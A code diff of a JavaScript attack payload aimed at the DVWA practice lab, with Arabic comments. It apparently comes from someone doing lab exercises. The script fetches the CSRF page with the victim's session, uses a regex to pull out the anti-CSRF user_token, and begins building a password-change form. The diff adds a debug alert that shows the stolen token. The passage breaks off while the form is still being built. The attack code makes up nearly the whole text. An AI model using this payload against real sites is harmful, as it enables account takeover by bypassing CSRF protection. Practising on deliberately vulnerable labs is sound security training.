@@ -1,11 +1,14 @@
-// payload.js
+// payload.js - Debug version
 fetch('/DVWA/vulnerabilities/csrf/', {credentials:'include'})
 .then(r => r.text())
 .then(t => {
-    // دور على user_token
+    // استخراج الـ user_token
     var m = t.match(/user_token'?\s+value='([^']+)'/);
     if (m) {
         var token = m[1];
+        // خطوة Debug: اعرض التوكن
+        alert("CSRF Token: " + token);
+
         // فورم تغيير الباسورد
         var f = document.createElement('form');
         f.method = 'POST';
